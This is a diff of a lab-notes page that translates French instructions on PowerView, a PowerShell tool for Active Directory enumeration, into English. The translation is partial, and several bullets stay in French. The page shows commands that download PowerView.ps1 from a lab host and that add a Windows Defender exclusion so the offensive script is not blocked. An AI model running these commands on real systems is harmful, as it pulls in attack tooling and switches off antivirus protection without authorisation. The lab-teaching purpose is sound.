@@ -1,64 +1,84 @@
 ---
+description: >-
+  Active Directory security notes for PowerView, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: magnifying-glass
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
 # PowerView
 
 {% embed url="https://github.com/PowerShellMafia/PowerSploit" %}
 
-### Objectif de PowerView
+### Purpose of PowerView
 
-**PowerView** est un module PowerShell utilisé pour faire de l’énumération Active Directory.
+**PowerView** is a PowerShell module used for Active Directory enumeration.
 
-Il permet notamment de récupérer des informations sur :
+In particular, it allows you to retrieve information on:
 
-* les utilisateurs du domaine ;
-* les groupes ;
+* domain users;
+* groups;
 * les ordinateurs ;
 * les sessions actives ;
-* les partages réseau ;
+* network shares;
 * les GPO ;
 * les ACL ;
-* les contrôleurs de domaine ;
-* les relations de forêt et de domaine.
+* domain controllers;
+* forest and domain relationships.
 
-Dans ce lab :
+In this lab:
 
-* sur `WS01`, on utilise **PowerView** ;
-* sur `WS02`, on utilise plutôt des commandes PowerShell natives ou le module Active Directory.
+* on `WS01`, we use **PowerView**;
+* on `WS02`, we instead use native PowerShell commands or the Active Directory module.
 
-### Récupération de PowerView
+### PowerView Recovery
 
-On récupère le script suivant depuis le projet **PowerSploit** :
+We retrieve the following script from the **PowerSploit** project:
 
 ```bash
 PowerSploit/Recon/PowerView.ps1
 ```
 
-Depuis la machine Windows, on peut le télécharger avec :
+From the Windows machine, you can download it with:
 
 ```powershell
 iwr -uri "http://172.16.0.2:8000/PowerView.ps1" -OutFile "PowerView.ps1"
 ```
 
-### Problème avec Windows Defender
+### Problem with Windows Defender
 
-Par défaut, **Windows Defender** peut bloquer `PowerView.ps1`, car il est souvent détecté comme outil offensif.
+By default, **Windows Defender** can block `PowerView.ps1`, as it is often detected as an offensive tool.
 
-Dans un environnement de lab, on peut ajouter le dossier courant en exclusion.
+In a lab environment, you can add the current folder as an exclusion.
 
-À exécuter en PowerShell administrateur :
+To run in PowerShell administrator:
 
 ```powershell
 Add-MpPreference -ExclusionPath (Get-Location).Path
 ```
 
-Ensuite, on importe PowerView :
+Then, we import PowerView:
 
 ```powershell
 . .\PowerView.ps1
 ```
 
-Le point suivi d’un espace permet de charger les fonctions du script dans la session PowerShell actuelle.
+The dot followed by a space loads the script functions into the current PowerShell session.
 
 <figure><img src="../../.gitbook/assets/image (3195).png" alt=""><figcaption></figcaption></figure>
